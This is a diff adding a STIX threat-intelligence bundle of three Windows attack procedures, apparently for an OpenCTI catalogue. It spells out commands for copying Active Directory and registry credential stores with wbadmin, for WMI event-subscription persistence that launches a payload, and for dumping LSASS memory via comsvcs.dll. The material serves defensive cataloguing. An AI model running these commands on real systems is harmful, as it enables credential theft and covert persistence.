@@ -1,0 +1,355 @@
+{
+  "type": "bundle",
+  "id": "bundle--169ea452-d54d-5538-a2be-a60b0733a9fd",
+  "objects": [
+    {
+      "type": "x-opencti-procedure",
+      "spec_version": "2.1",
+      "id": "x-opencti-procedure--8a1f3c52-6d0e-4b7a-9c2e-5f4d3b2a1e07",
+      "created": "2026-11-23T09:00:00.000Z",
+      "modified": "2026-11-23T09:00:00.000Z",
+      "name": "Copy credential stores via wbadmin backup",
+      "description": "Read the VSS-locked Active Directory database and the SYSTEM and SECURITY hives with the signed Windows backup utility, staging the copies on a loopback administrative share so the credential stores can be cracked offline.",
+      "platforms": [
+        "Windows"
+      ],
+      "tactics": [
+        "credential-access"
+      ],
+      "x_technique_refs": [
+        "attack-pattern--a0c46471-d475-5af0-aa38-bf2f447fad21",
+        "attack-pattern--db750ea3-8749-5267-8b98-138bbc739cf7",
+        "attack-pattern--df4cb5dd-7934-5d63-be09-c5a5b31c5bbd"
+      ],
+      "x_procedure_type": "reporting",
+      "confidence": 75,
+      "extensions": {
+        "extension-definition--b422519e-c47a-439d-9195-0f16b94fa889": {
+          "extension_type": "new-sdo"
+        }
+      }
+    },
+    {
+      "type": "process",
+      "spec_version": "2.1",
+      "id": "process--79939eb3-0b94-5519-8deb-c6af369d9847",
+      "command_line": "wbadmin.exe"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
+      "id": "relationship--7e828215-8946-5688-b73c-3b2fca09825f",
+      "created": "2026-11-23T09:00:00.000Z",
+      "modified": "2026-11-23T09:00:00.000Z",
+      "relationship_type": "component-of",
+      "source_ref": "process--79939eb3-0b94-5519-8deb-c6af369d9847",
+      "target_ref": "x-opencti-procedure--8a1f3c52-6d0e-4b7a-9c2e-5f4d3b2a1e07",
+      "x_component_index": 0,
+      "x_component_type": "primary"
+    },
+    {
+      "type": "text",
+      "spec_version": "2.1",
+      "id": "text--c07dc438-a8ec-5a7d-aa5d-105c264011df",
+      "value": "wbadmin start backup -quiet"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
+      "id": "relationship--8fc2adee-311d-5368-84d9-8fedc0612413",
+      "created": "2026-11-23T09:00:00.000Z",
+      "modified": "2026-11-23T09:00:00.000Z",
+      "relationship_type": "component-of",
+      "source_ref": "text--c07dc438-a8ec-5a7d-aa5d-105c264011df",
+      "target_ref": "x-opencti-procedure--8a1f3c52-6d0e-4b7a-9c2e-5f4d3b2a1e07",
+      "x_component_index": 1,
+      "x_component_type": "primary"
+    },
+    {
+      "type": "text",
+      "spec_version": "2.1",
+      "id": "text--3ab3511d-0ec2-5627-9b22-9e201051d09c",
+      "value": "-backuptarget:\\\\127.0.0.1\\C$\\ProgramData\\"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
+      "id": "relationship--6172ac11-9e66-5794-b735-6f09e9e8e933",
+      "created": "2026-11-23T09:00:00.000Z",
+      "modified": "2026-11-23T09:00:00.000Z",
+      "relationship_type": "component-of",
+      "source_ref": "text--3ab3511d-0ec2-5627-9b22-9e201051d09c",
+      "target_ref": "x-opencti-procedure--8a1f3c52-6d0e-4b7a-9c2e-5f4d3b2a1e07",
+      "x_component_index": 2,
+      "x_component_type": "secondary"
+    },
+    {
+      "type": "text",
+      "spec_version": "2.1",
+      "id": "text--5a5a694c-0e50-5025-84cd-7139aeae51be",
+      "value": "-include:\"C:\\windows\\NTDS\\ntds.dit, C:\\windows\\system32\\config\\SYSTEM, C:\\windows\\system32\\config\\SECURITY\""
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
+      "id": "relationship--4c1c7fe9-89b6-59ad-b76d-5dd40f0d3e6f",
+      "created": "2026-11-23T09:00:00.000Z",
+      "modified": "2026-11-23T09:00:00.000Z",
+      "relationship_type": "component-of",
+      "source_ref": "text--5a5a694c-0e50-5025-84cd-7139aeae51be",
+      "target_ref": "x-opencti-procedure--8a1f3c52-6d0e-4b7a-9c2e-5f4d3b2a1e07",
+      "x_component_index": 3,
+      "x_component_type": "secondary"
+    },
+    {
+      "type": "x-opencti-procedure",
+      "spec_version": "2.1",
+      "id": "x-opencti-procedure--3e9b7d14-2c5a-4f86-8b01-7a6c5d4e3f29",
+      "created": "2026-11-23T09:00:00.000Z",
+      "modified": "2026-11-23T09:00:00.000Z",
+      "name": "Establish persistence via WMI event subscription",
+      "description": "Create a WMI event filter, a command line event consumer and the binding between them in the root/subscription namespace from PowerShell, so WMI runs a payload when the system uptime condition is met.",
+      "platforms": [
+        "Windows"
+      ],
+      "tactics": [
+        "persistence",
+        "execution"
+      ],
+      "x_technique_refs": [
+        "attack-pattern--d1d821a6-9637-57ea-90d1-fed293381959",
+        "attack-pattern--b4d20430-6a7e-59fd-b2e4-8d3f6be56a6a"
+      ],
+      "x_procedure_type": "reporting",
+      "confidence": 75,
+      "extensions": {
+        "extension-definition--b422519e-c47a-439d-9195-0f16b94fa889": {
+          "extension_type": "new-sdo"
+        }
+      }
+    },
+    {
+      "type": "process",
+      "spec_version": "2.1",
+      "id": "process--dc2013a3-c788-5a5f-b2fe-5fa2ab159eda",
+      "command_line": "powershell.exe"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
+      "id": "relationship--a7587210-de79-5d35-bc7f-35909a943219",
+      "created": "2026-11-23T09:00:00.000Z",
+      "modified": "2026-11-23T09:00:00.000Z",
+      "relationship_type": "component-of",
+      "source_ref": "process--dc2013a3-c788-5a5f-b2fe-5fa2ab159eda",
+      "target_ref": "x-opencti-procedure--3e9b7d14-2c5a-4f86-8b01-7a6c5d4e3f29",
+      "x_component_index": 0,
+      "x_component_type": "primary"
+    },
+    {
+      "type": "text",
+      "spec_version": "2.1",
+      "id": "text--72fdb35f-5dff-59d3-b5a7-f75475c0dd80",
+      "value": "powershell Set-WmiInstance"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
+      "id": "relationship--cafd3fc2-e81d-5a5a-887d-8687636cd58a",
+      "created": "2026-11-23T09:00:00.000Z",
+      "modified": "2026-11-23T09:00:00.000Z",
+      "relationship_type": "component-of",
+      "source_ref": "text--72fdb35f-5dff-59d3-b5a7-f75475c0dd80",
+      "target_ref": "x-opencti-procedure--3e9b7d14-2c5a-4f86-8b01-7a6c5d4e3f29",
+      "x_component_index": 1,
+      "x_component_type": "primary"
+    },
+    {
+      "type": "text",
+      "spec_version": "2.1",
+      "id": "text--c0d00d42-e6cf-5e58-9cf4-09f25049e2a5",
+      "value": "-Namespace root/subscription"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
+      "id": "relationship--80e6bc8f-e180-53e1-853b-052e97442a1f",
+      "created": "2026-11-23T09:00:00.000Z",
+      "modified": "2026-11-23T09:00:00.000Z",
+      "relationship_type": "component-of",
+      "source_ref": "text--c0d00d42-e6cf-5e58-9cf4-09f25049e2a5",
+      "target_ref": "x-opencti-procedure--3e9b7d14-2c5a-4f86-8b01-7a6c5d4e3f29",
+      "x_component_index": 2,
+      "x_component_type": "secondary"
+    },
+    {
+      "type": "text",
+      "spec_version": "2.1",
+      "id": "text--e28fde0b-4584-5bc6-8feb-6f18201284fd",
+      "value": "-Class __EventFilter"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
+      "id": "relationship--5f09fc36-edd1-59c7-85b0-e7ae8d6cc4e3",
+      "created": "2026-11-23T09:00:00.000Z",
+      "modified": "2026-11-23T09:00:00.000Z",
+      "relationship_type": "component-of",
+      "source_ref": "text--e28fde0b-4584-5bc6-8feb-6f18201284fd",
+      "target_ref": "x-opencti-procedure--3e9b7d14-2c5a-4f86-8b01-7a6c5d4e3f29",
+      "x_component_index": 3,
+      "x_component_type": "secondary"
+    },
+    {
+      "type": "text",
+      "spec_version": "2.1",
+      "id": "text--d4c0ed30-0ae7-5464-b19f-c5cfde837e06",
+      "value": "SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA 'Win32_PerfFormattedData_PerfOS_System' AND TargetInstance.SystemUpTime >= 200 AND TargetInstance.SystemUpTime < 320"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
+      "id": "relationship--d6b5b849-6fc2-5193-861e-5d894f91e7c8",
+      "created": "2026-11-23T09:00:00.000Z",
+      "modified": "2026-11-23T09:00:00.000Z",
+      "relationship_type": "component-of",
+      "source_ref": "text--d4c0ed30-0ae7-5464-b19f-c5cfde837e06",
+      "target_ref": "x-opencti-procedure--3e9b7d14-2c5a-4f86-8b01-7a6c5d4e3f29",
+      "x_component_index": 4,
+      "x_component_type": "secondary"
+    },
+    {
+      "type": "text",
+      "spec_version": "2.1",
+      "id": "text--71cb70ec-07f2-513b-837f-3546c3cc8c17",
+      "value": "-Class CommandLineEventConsumer"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
+      "id": "relationship--6deb42a9-a697-5479-bf51-166a85d69830",
+      "created": "2026-11-23T09:00:00.000Z",
+      "modified": "2026-11-23T09:00:00.000Z",
+      "relationship_type": "component-of",
+      "source_ref": "text--71cb70ec-07f2-513b-837f-3546c3cc8c17",
+      "target_ref": "x-opencti-procedure--3e9b7d14-2c5a-4f86-8b01-7a6c5d4e3f29",
+      "x_component_index": 5,
+      "x_component_type": "secondary"
+    },
+    {
+      "type": "text",
+      "spec_version": "2.1",
+      "id": "text--4282dabc-6962-5f06-86f2-540017e4f5b8",
+      "value": "cmd.exe /c C:\\Windows\\Temp\\payload.exe"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
+      "id": "relationship--49a25442-174c-585c-a89c-5e7ca67174be",
+      "created": "2026-11-23T09:00:00.000Z",
+      "modified": "2026-11-23T09:00:00.000Z",
+      "relationship_type": "component-of",
+      "source_ref": "text--4282dabc-6962-5f06-86f2-540017e4f5b8",
+      "target_ref": "x-opencti-procedure--3e9b7d14-2c5a-4f86-8b01-7a6c5d4e3f29",
+      "x_component_index": 6,
+      "x_component_type": "secondary"
+    },
+    {
+      "type": "text",
+      "spec_version": "2.1",
+      "id": "text--2e0f49d4-6531-5ae7-9957-1ceae1cea1f5",
+      "value": "-Class __FilterToConsumerBinding"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
+      "id": "relationship--eed0c1aa-b535-5683-92d5-69820c941c90",
+      "created": "2026-11-23T09:00:00.000Z",
+      "modified": "2026-11-23T09:00:00.000Z",
+      "relationship_type": "component-of",
+      "source_ref": "text--2e0f49d4-6531-5ae7-9957-1ceae1cea1f5",
+      "target_ref": "x-opencti-procedure--3e9b7d14-2c5a-4f86-8b01-7a6c5d4e3f29",
+      "x_component_index": 7,
+      "x_component_type": "secondary"
+    },
+    {
+      "type": "x-opencti-procedure",
+      "spec_version": "2.1",
+      "id": "x-opencti-procedure--d36fa086-c251-482a-9b2a-45c971f1e985",
+      "created": "2026-11-23T09:00:00.000Z",
+      "modified": "2026-11-23T09:00:00.000Z",
+      "name": "Dump LSASS memory with comsvcs.dll MiniDump",
+      "description": "Write a full memory dump of the LSASS process to disk with the MiniDump export of the signed comsvcs.dll, loaded through rundll32, so credentials can be extracted offline.\n\nCommand: `rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump <lsass PID> C:\\Windows\\Temp\\lsass.dmp full`, where `<lsass PID>` is the process id of lsass.exe on the target.",
+      "platforms": [
+        "Windows"
+      ],
+      "tactics": [
+        "credential-access"
+      ],
+      "x_technique_refs": [
+        "attack-pattern--daf76c9d-477a-5004-be6c-73dc129b5e4d"
+      ],
+      "x_procedure_type": "reporting",
+      "confidence": 75,
+      "extensions": {
+        "extension-definition--b422519e-c47a-439d-9195-0f16b94fa889": {
+          "extension_type": "new-sdo"
+        }
+      }
+    },
+    {
+      "type": "process",
+      "spec_version": "2.1",
+      "id": "process--f8f4c638-088a-5bda-b580-b35095db4329",
+      "command_line": "rundll32.exe"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
+      "id": "relationship--c793c0c3-58ed-5f8c-a2bd-8b1ec1391fe7",
+      "created": "2026-11-23T09:00:00.000Z",
+      "modified": "2026-11-23T09:00:00.000Z",
+      "relationship_type": "component-of",
+      "source_ref": "process--f8f4c638-088a-5bda-b580-b35095db4329",
+      "target_ref": "x-opencti-procedure--d36fa086-c251-482a-9b2a-45c971f1e985",
+      "x_component_index": 0,
+      "x_component_type": "primary"
+    },
+    {
+      "type": "file",
+      "spec_version": "2.1",
+      "id": "file--29eef5d4-0c8d-53ba-9e08-fc825a562368",
+      "name": "C:\\Windows\\System32\\comsvcs.dll"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
+      "id": "relationship--543dfb72-eb6e-5cf8-8486-2343ffd7333a",
+      "created": "2026-11-23T09:00:00.000Z",
+      "modified": "2026-11-23T09:00:00.000Z",
+      "relationship_type": "component-of",
+      "source_ref": "file--29eef5d4-0c8d-53ba-9e08-fc825a562368",
+      "target_ref": "x-opencti-procedure--d36fa086-c251-482a-9b2a-45c971f1e985",
+      "x_component_index": 1,
+      "x_component_type": "primary"
+    },
+    {
+      "type": "file",
+      "spec_version": "2.1",
+      "id": "file--1dac5a85-6745-50ff-b1cc-6f3355a861a1",
+      "name": "C:\\Windows\\Temp\\lsass.dmp"
+    },
+    {
+      "type": "relationship",
+      "spec_version": "2.1",
+      "id": "relationship--a6ab9588-9e13-52ea-8c2d-0c7d31023faa",
+      "created": "2026-11-23T09:00:00.000Z",
+      "modified": "2026-11-23T09:00:00.000Z",
+      "relationship_type": "component-of",
+      "source_ref": "file--1dac5a85-6745-50ff-b1cc-6f3355a861a1",
+      "target_ref": "x-opencti-procedure--d36fa086-c251-482a-9b2a-45c971f1e985",
+      "x_component_index": 2,
+      "x_component_type": "secondary"
+    }
+  ]
+}
